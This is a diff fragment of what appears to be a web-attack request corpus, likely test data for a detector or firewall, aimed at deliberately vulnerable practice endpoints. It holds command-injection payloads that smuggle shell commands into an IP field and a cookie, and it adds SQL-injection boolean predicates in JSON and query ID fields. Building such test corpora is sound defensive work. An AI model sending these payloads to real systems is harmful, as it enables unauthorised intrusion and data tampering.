@@ -6984,3 +6984,13 @@ POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlenco
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27who%27&Submit=Submit"
 POST /vulnerabilities/exec/ header="Content-Type: application/x-www-form-urlencoded" body="ip=localhost%3B%27ip%27+a&Submit=Submit"
 GET / header="Cookie: cmd=127.0.0.1%3Barch"
+
+# --- BaaRai/ARTEX round-4 (reasoning_effort=max) follow-up (2026-12-26):
+#     quote-free numeric arithmetic boolean predicates in unquoted JSON/query
+#     numeric ID fields (`{"id":"5*(1=1)"}`, `{"id":"5*(1=2)"}`, `{"id":"5*0"}`). ---
+POST /vulnerabilities/authbypass/change_user_details.php header="Content-Type: application/json" body="{\"id\":\"5*(1=1)\",\"first_name\":\"Bob\",\"surname\":\"Smith\"}"
+POST /vulnerabilities/authbypass/change_user_details.php header="Content-Type: application/json" body="{\"id\":\"5*(1=2)\",\"first_name\":\"Bob\",\"surname\":\"Smith\"}"
+POST /vulnerabilities/authbypass/change_user_details.php header="Content-Type: application/json" body="{\"id\":\"(1=1)*5\",\"first_name\":\"Bob\",\"surname\":\"Smith\"}"
+POST /vulnerabilities/authbypass/change_user_details.php header="Content-Type: application/json" body="{\"id\":\"5*(1)\",\"first_name\":\"Bob\",\"surname\":\"Smith\"}"
+POST /vulnerabilities/authbypass/change_user_details.php header="Content-Type: application/json" body="{\"id\":\"5*0\",\"first_name\":\"Bob\",\"surname\":\"Smith\"}"
+GET /api/user?id=5*(1=1)
